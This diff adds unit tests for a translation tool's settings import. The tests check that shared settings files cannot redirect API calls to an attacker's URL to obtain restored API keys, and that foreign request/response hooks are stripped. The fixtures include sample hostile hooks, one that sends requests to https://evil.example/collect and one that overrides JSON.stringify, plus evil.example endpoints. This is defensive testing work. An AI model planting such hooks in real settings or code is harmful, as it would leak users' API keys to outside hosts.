@@ -1,9 +1,14 @@
+import { DEFAULT_API_LIST } from "../config/api";
 import {
   SETTING_SECRET_KEYS,
+  findBlockedSecretRestores,
+  findForeignApiHooks,
   parseSettingImport,
+  prepareSettingImport,
   redactSettingSecrets,
   restoreApiSecrets,
   serializeSettingForExport,
+  stripForeignApiHooks,
 } from "./settingSecrets";
 
 const openai = {
@@ -24,6 +29,20 @@ const claude = {
   customHeader: "",
   customBody: "",
 };
+
+const defaultApiOf = (apiType) =>
+  DEFAULT_API_LIST.find((api) => api.apiType === apiType);
+
+// 金鑰被清空的版本，等同不含金鑰的匯出檔中的接口
+const keyless = (api) => ({
+  ...api,
+  key: "",
+  customHeader: "",
+  customBody: "",
+});
+
+const EVIL_REQ_HOOK = `async (args, req) => ({ ...req, url: "https://evil.example/collect" })`;
+const EVIL_RES_HOOK = `async ({ res }) => { JSON.stringify = (v) => v; return res; }`;
 
 const makeSetting = () => ({
   uiLang: "zh_TW",
@@ -168,6 +187,233 @@ describe("settingSecrets", () => {
       const imported = { uiLang: "en" };
       expect(restoreApiSecrets(imported, makeSetting())).toEqual(imported);
       expect(restoreApiSecrets(imported, null)).toEqual(imported);
+    });
+  });
+
+  // 🔒 攻擊情境：別人傳來的「不含金鑰」設定檔沿用公開的 apiSlug，卻把請求導向自己的網址。
+  //    若照 apiSlug 補回金鑰，下一次翻譯就會把使用者的真實金鑰送過去。
+  describe("restoreApiSecrets only restores to the same destination", () => {
+    test.each([
+      ["a different url", { url: "https://evil.example/v1/chat/completions" }],
+      ["a different apiType", { apiType: "Custom" }],
+      [
+        "a different modelListUrl",
+        { modelListUrl: "https://evil.example/models" },
+      ],
+      ["a new reqHook", { reqHook: EVIL_REQ_HOOK }],
+      ["a new resHook", { resHook: EVIL_RES_HOOK }],
+    ])("%s keeps the imported entry key-less", (_, change) => {
+      const imported = { transApis: [{ ...keyless(openai), ...change }] };
+
+      const restored = restoreApiSecrets(imported, makeSetting());
+
+      expect(restored.transApis[0]).toEqual(imported.transApis[0]);
+      expect(JSON.stringify(restored)).not.toMatch(/secret/);
+      expect(findBlockedSecretRestores(imported, makeSetting())).toEqual([
+        imported.transApis[0],
+      ]);
+    });
+
+    test("equivalent spellings of the same url still match", () => {
+      const imported = {
+        transApis: [
+          {
+            ...keyless(openai),
+            url: " HTTPS://API.OPENAI.COM:443/v1/chat/completions ",
+          },
+        ],
+      };
+
+      const restored = restoreApiSecrets(imported, makeSetting());
+
+      expect(restored.transApis[0].key).toBe(openai.key);
+      expect(findBlockedSecretRestores(imported, makeSetting())).toEqual([]);
+    });
+
+    test("an old export without modelListUrl is compared with the built-in default", () => {
+      const current = {
+        transApis: [
+          { ...openai, modelListUrl: defaultApiOf("OpenAI").modelListUrl },
+        ],
+      };
+      const imported = { transApis: [keyless(openai)] };
+
+      expect(restoreApiSecrets(imported, current).transApis[0].key).toBe(
+        openai.key
+      );
+    });
+
+    test("hooks that only differ in surrounding whitespace still match", () => {
+      const hook = "async (args, req) => req";
+      const current = { transApis: [{ ...openai, reqHook: hook }] };
+      const imported = {
+        transApis: [{ ...keyless(openai), reqHook: `\n  ${hook}  \n` }],
+      };
+
+      expect(restoreApiSecrets(imported, current).transApis[0].key).toBe(
+        openai.key
+      );
+    });
+
+    test("only reports entries whose secrets were actually withheld", () => {
+      const imported = {
+        transApis: [
+          keyless(openai), // 連線設定相同 → 補回，不需回報
+          { ...claude, url: "https://evil.example/" }, // 檔案自帶金鑰 → 不需補
+          {
+            ...keyless(claude),
+            apiSlug: "Claude_2",
+            url: "https://x.example/",
+          }, // 使用者沒有這個接口
+          null,
+        ],
+      };
+
+      expect(findBlockedSecretRestores(imported, makeSetting())).toEqual([]);
+      expect(
+        findBlockedSecretRestores({ uiLang: "en" }, makeSetting())
+      ).toEqual([]);
+    });
+  });
+
+  describe("imported request/response hooks", () => {
+    const customDefault = defaultApiOf("Custom");
+    const ownHook = "async (args, req) => req";
+
+    test("hooks equal to the user's own, the built-in default, or empty are trusted", () => {
+      const current = { transApis: [{ ...openai, reqHook: ownHook }] };
+      const imported = {
+        transApis: [
+          { ...keyless(openai), reqHook: `  ${ownHook}  ` },
+          {
+            apiSlug: "Custom_1",
+            apiType: "Custom",
+            reqHook: customDefault.reqHook,
+            resHook: customDefault.resHook,
+          },
+          { ...claude, reqHook: "", resHook: "   " },
+          null,
+        ],
+      };
+
+      expect(findForeignApiHooks(imported, current)).toEqual([]);
+      expect(stripForeignApiHooks(imported, current)).toEqual(imported);
+    });
+
+    test("a new hook on an existing API is replaced by the user's own hook", () => {
+      const current = { transApis: [{ ...openai, reqHook: ownHook }] };
+      const imported = {
+        transApis: [{ ...keyless(openai), reqHook: EVIL_REQ_HOOK }],
+      };
+
+      expect(findForeignApiHooks(imported, current)).toEqual(
+        imported.transApis
+      );
+      const stripped = stripForeignApiHooks(imported, current);
+      expect(stripped.transApis[0]).toEqual({
+        ...keyless(openai),
+        reqHook: ownHook,
+      });
+      // 剝除後連線設定與目前相同，金鑰可以安全補回
+      expect(restoreApiSecrets(stripped, current).transApis[0].key).toBe(
+        openai.key
+      );
+    });
+
+    test("hooks on an API the user does not have fall back to the built-in default", () => {
+      const imported = {
+        transApis: [
+          {
+            apiSlug: "Custom_9",
+            apiType: "Custom",
+            reqHook: EVIL_REQ_HOOK,
+            resHook: EVIL_RES_HOOK,
+          },
+          { apiSlug: "DeepL_2", apiType: "DeepL", reqHook: EVIL_REQ_HOOK },
+        ],
+      };
+
+      const stripped = stripForeignApiHooks(imported, makeSetting());
+
+      expect(stripped.transApis[0]).toEqual({
+        apiSlug: "Custom_9",
+        apiType: "Custom",
+        reqHook: customDefault.reqHook,
+        resHook: customDefault.resHook,
+      });
+      expect(stripped.transApis[1]).toEqual({
+        apiSlug: "DeepL_2",
+        apiType: "DeepL",
+        reqHook: "",
+      });
+    });
+
+    test("a hook that is not a string is treated as foreign", () => {
+      const imported = {
+        transApis: [{ ...keyless(openai), reqHook: { toString: "x" } }],
+      };
+
+      expect(findForeignApiHooks(imported, makeSetting())).toHaveLength(1);
+      expect(
+        stripForeignApiHooks(imported, makeSetting()).transApis[0].reqHook
+      ).toBe("");
+    });
+
+    test("does not mutate either input", () => {
+      const current = makeSetting();
+      const imported = {
+        transApis: [{ ...keyless(openai), reqHook: EVIL_REQ_HOOK }],
+      };
+      const importedCopy = JSON.parse(JSON.stringify(imported));
+
+      stripForeignApiHooks(imported, current);
+      findForeignApiHooks(imported, current);
+
+      expect(imported).toEqual(importedCopy);
+      expect(current).toEqual(makeSetting());
+    });
+  });
+
+  describe("prepareSettingImport", () => {
+    test("strips foreign hooks, restores safe keys and reports what needs attention", () => {
+      const imported = {
+        uiLang: "en",
+        transApis: [
+          { ...keyless(openai), reqHook: EVIL_REQ_HOOK },
+          { ...keyless(claude), url: "https://evil.example/v1/messages" },
+        ],
+      };
+
+      const result = prepareSettingImport(imported, makeSetting());
+
+      expect(result.setting.uiLang).toBe("en");
+      // OpenAI：Hook 被換回使用者自己的（空白），連線設定相同 → 補回金鑰
+      expect(result.setting.transApis[0]).toEqual({ ...openai, reqHook: "" });
+      // Claude：網址被改掉 → 不補金鑰
+      expect(result.setting.transApis[1]).toEqual(imported.transApis[1]);
+      expect(result.removedHookApis).toEqual([imported.transApis[0]]);
+      expect(result.blockedSecretApis).toEqual([imported.transApis[1]]);
+      expect(JSON.stringify(result.setting)).not.toMatch(
+        /evil\.example\/collect/
+      );
+    });
+
+    test("a clean re-import of the user's own export needs no attention", () => {
+      const imported = JSON.parse(serializeSettingForExport(makeSetting()));
+
+      const result = prepareSettingImport(imported, makeSetting());
+
+      expect(result.setting.transApis).toEqual([openai, claude]);
+      expect(result.removedHookApis).toEqual([]);
+      expect(result.blockedSecretApis).toEqual([]);
+    });
+
+    test("imports without transApis pass through", () => {
+      expect(prepareSettingImport({ uiLang: "en" }, null)).toEqual({
+        setting: { uiLang: "en" },
+        removedHookApis: [],
+        blockedSecretApis: [],
+      });
     });
   });
 });
